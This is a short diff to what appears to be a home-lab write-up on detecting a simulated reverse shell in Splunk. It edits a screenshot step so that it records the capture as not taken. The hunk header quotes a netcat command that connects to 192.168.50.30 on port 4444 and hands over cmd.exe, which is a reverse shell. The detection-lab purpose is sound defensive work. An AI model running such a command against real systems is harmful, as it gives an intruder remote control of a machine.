@@ -56,4 +56,4 @@ nc.exe 192.168.50.30 4444 -e cmd.exe
 - Splunk query showing the Event ID 3 network connection.
 - Splunk query showing the Process Command Line.
 
-Save as: `Screenshots/Attack_Simulations/Reverse_Shell_Connection.png`
+**Screenshot status:** not captured. `Screenshots/Attack_Simulations/` is a placeholder only.
